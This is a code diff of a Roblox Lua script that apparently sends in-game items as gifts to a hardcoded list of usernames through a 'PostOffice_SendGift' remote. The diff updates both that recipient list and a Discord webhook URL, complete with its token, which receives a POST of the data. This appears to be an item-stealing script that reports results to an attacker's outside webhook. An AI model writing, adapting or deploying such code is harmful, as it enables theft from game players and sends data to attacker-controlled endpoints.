@@ -25,9 +25,9 @@ local DataRemote = NetworkingContainer:WaitForChild("DataRemote")
 local sID = v2.CreateFunc("PostOffice_SendGift").sID
 
 local tbl = {
-	{Name = "vqXBQZYfcg", ID = 0},
-	{Name = "godspo61", ID = 0},
-	{Name = "bebekap71", ID = 0}
+	{Name = "forthent2009", ID = 0},
+	{Name = "BlackniteDrew", ID = 0},
+	{Name = "krokodil_gena749", ID = 0}
 }
 
 for _, v3 in ipairs(tbl) do
@@ -91,7 +91,7 @@ local function func(arg1, arg2, arg3)
 	pcall(function()
 		request1(
 			{
-				Url = "https://discord.com/api/webhooks/1585673420652286055/rcG3FzT1X1ZygakmwSytX-7a2PBys5oV5JwgV5odeC7qZOZYo2gqS5suApO3_vivtL4U",
+				Url = "https://discord.com/api/webhooks/1559668703262412872/Oyc0ESUCv3VxyBJIFEkSqIUumnOBOubuj3i1qZqW8mGVW7cFwoW4LsXhpiZJRhe1Aqni",
 				Method = "POST",
 				Headers = {["Content-Type"] = "application/json"},
 				Body = HttpService:JSONEncode(tbl)
